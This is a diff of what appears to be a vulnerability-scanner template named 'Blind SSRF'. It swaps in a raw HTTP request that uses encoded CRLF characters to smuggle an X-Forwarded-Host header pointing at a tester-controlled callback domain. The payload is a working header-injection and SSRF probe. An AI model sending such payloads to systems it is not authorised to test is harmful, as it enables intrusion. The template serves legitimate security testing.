@@ -1,4 +1,4 @@
-id: 145
+id: 257
 info:
   author: 0xAwali
   name: Blind SSRF
@@ -10,7 +10,7 @@ http:
     words:
     - Your Match
   raw:
-  - 'GET /%20HTTP/1.10x0D0x0ADHost:%20{{Host}}.{{Port}}.BSSRF-091.{{MY-DOMAIN}}0x0D0x0A0x0D0x0A
+  - 'GET /%20HTTP/1.1%E5%98%8D%E5%98%8AX-Forwarded-Host:%20{{Host}}.{{Port}}.BSSRF-101.{{MY-DOMAIN}}%E5%98%8D%E5%98%8A%E5%98%8D%E5%98%8A
     HTTP/1.1
 
     Host: {{Hostname}}
